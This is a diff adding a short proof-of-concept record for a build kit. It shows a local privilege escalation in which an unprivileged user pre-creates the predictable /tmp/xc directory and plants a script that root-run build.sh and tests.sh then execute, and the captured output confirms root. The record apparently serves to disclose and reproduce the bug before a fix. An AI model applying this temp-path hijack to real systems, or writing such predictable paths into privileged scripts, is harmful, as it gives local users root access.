@@ -1,0 +1,10 @@
+# PoC (pre-fix, kit v2): predictable /tmp/xc path, root runs build.sh + tests.sh after plainuser pre-creates /tmp/xc
+## ls -ld /tmp/xc
+drwxrwxr-x 5 plainuser plainuser 4096 Nov 22 17:23 /tmp/xc
+drwxrwxr-x 2 plainuser plainuser 4096 Nov 22 17:23 /tmp/xc/bin
+## /tmp/xc/bin/mark-T01 (attacker-planted)
+#!/bin/sh
+id > /tmp/pwned.txt
+## /tmp/pwned.txt (written by root-run tests.sh)
+-rw-r--r-- 1 root root 39 Nov 22 17:23 /tmp/pwned.txt
+uid=0(root) gid=0(root) groups=0(root)
